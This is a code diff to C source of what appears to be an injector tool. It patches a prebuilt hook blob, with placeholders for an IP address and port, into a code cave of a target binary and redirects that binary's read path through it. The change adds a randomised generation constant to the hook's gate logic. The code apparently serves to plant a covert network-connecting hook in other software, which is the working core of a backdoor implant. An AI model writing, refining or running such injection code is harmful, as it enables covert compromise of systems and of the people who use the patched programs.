@@ -42,6 +42,7 @@
 #include <sys/types.h>
 #include <sys/uio.h>
 #include <sys/wait.h>
+#include <time.h>
 #include <unistd.h>
 
 #include "hook_blob.h"
@@ -97,6 +98,7 @@ enum {
 #define SEN_JMP_READ  0xD1E2F3A4u
 #define SEN_IP        0x12345678u
 #define SEN_PORT      0xA55Au
+#define SEN_GATE_GEN  0x13579BDFu
 
 struct layout {
     char path[PATH_MAX];
@@ -836,7 +838,7 @@ static uint32_t find_u16_uniq(const uint8_t *b, size_t len, uint16_t v)
 }
 
 static int build_hook_blob(const struct layout *L, uint32_t ip_le, uint16_t port_be,
-                           uint8_t *out, size_t outsz)
+                           uint32_t gen, uint8_t *out, size_t outsz)
 {
     if (hook_blob_len > outsz) return -1;
     memcpy(out, hook_blob, hook_blob_len);
@@ -854,8 +856,23 @@ static int build_hook_blob(const struct layout *L, uint32_t ip_le, uint16_t port
         return -1;
     }
 
-    /* gate cmp: 83 3d <disp32> 00  -> RIP = disp_off + 5 */
-    int32_t d = (int32_t)(L->gate_va - (L->cave_va + o_gcmp + 5));
+    /* generation constants: two occurrences of SEN_GATE_GEN (cmp imm + mov imm) */
+    uint32_t gen_offs[4];
+    int ngen = 0;
+    for (size_t i = 0; i + 4 <= len && ngen < 4; i++) {
+        uint32_t v;
+        memcpy(&v, out + i, 4);
+        if (v == SEN_GATE_GEN) { gen_offs[ngen++] = (uint32_t)i; i += 3; }
+    }
+    if (ngen != 2) {
+        fprintf(stderr, "[-] hook blob generation sentinel count=%d (want 2)\n", ngen);
+        return -1;
+    }
+    memcpy(out + gen_offs[0], &gen, 4);
+    memcpy(out + gen_offs[1], &gen, 4);
+
+    /* gate cmp: 81 3d <disp32> <imm32> -> RIP = disp_off + 8 */
+    int32_t d = (int32_t)(L->gate_va - (L->cave_va + o_gcmp + 8));
     memcpy(out + o_gcmp, &d, 4);
     /* gate mov: c7 05 <disp32> imm32 -> RIP = disp_off + 8 */
     d = (int32_t)(L->gate_va - (L->cave_va + o_gmov + 8));
@@ -1396,7 +1413,10 @@ static int cmd_inject(int argc, char **argv)
 
     uint8_t blob[2048];
     if (hook_blob_len > sizeof(blob)) { fprintf(stderr, "[-] hook blob too large\n"); return 1; }
-    if (build_hook_blob(&L, ip_le, port_be, blob, sizeof(blob)) < 0) return 1;
+    uint32_t gen = (uint32_t)time(NULL) ^ ((uint32_t)getpid() << 16) ^ 0x9E3779B9u;
+    if (gen == 0 || gen == 1)
+        gen = 2;
+    if (build_hook_blob(&L, ip_le, port_be, gen, blob, sizeof(blob)) < 0) return 1;
 
     uint8_t orig[16];
     if (pread_full(L.fd, orig, sizeof(orig), (off_t)L.read_foff) < 0) return 1;
